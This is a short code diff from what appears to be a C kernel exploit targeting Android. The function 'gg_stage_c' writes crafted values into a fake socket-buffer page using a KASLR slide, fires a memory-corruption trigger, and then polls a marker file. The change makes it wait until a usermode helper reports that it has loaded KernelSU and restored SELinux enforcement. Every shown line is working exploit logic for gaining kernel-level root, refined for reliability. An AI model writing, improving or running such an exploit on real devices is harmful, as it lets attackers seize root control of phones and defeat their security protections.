@@ -3820,19 +3820,26 @@ static int gg_stage_c(uint64_t slide, uint64_t P,
 	put_u32_le(pageU, GG_UMH_SHINFO_OFF + 0x20, 0x1000);
 	if (gg_trigger(P + GG_UMH_SKB_OFF) != 0)
 		return -1;
-	for (i = 0; i < 200; i++) {
+	for (i = 0; i < 400; i++) {
 		int fd = open(marker_path, O_RDONLY | O_CLOEXEC);
 
 		if (fd >= 0) {
-			char buf[1024];
+			char buf[4096];
 			ssize_t n = read(fd, buf, sizeof(buf) - 1);
 
 			close(fd);
 			if (n > 0) {
 				buf[n] = 0;
-				fprintf(stderr, "GG_MARKER_FOUND %s\n%s\n",
-					marker_path, buf);
-				return 0;
+				/* Wait for the helper to finish the KernelSU
+				 * late-load and enforce restore, not just its
+				 * first marker write. */
+				if (strstr(buf, "KSU_HELPER_DONE") != NULL ||
+				    strstr(buf, "UMH_HELPER_DONE") != NULL) {
+					fprintf(stderr,
+						"GG_MARKER_FOUND %s\n%s\n",
+						marker_path, buf);
+					return 0;
+				}
 			}
 		}
 		usleep(50000);
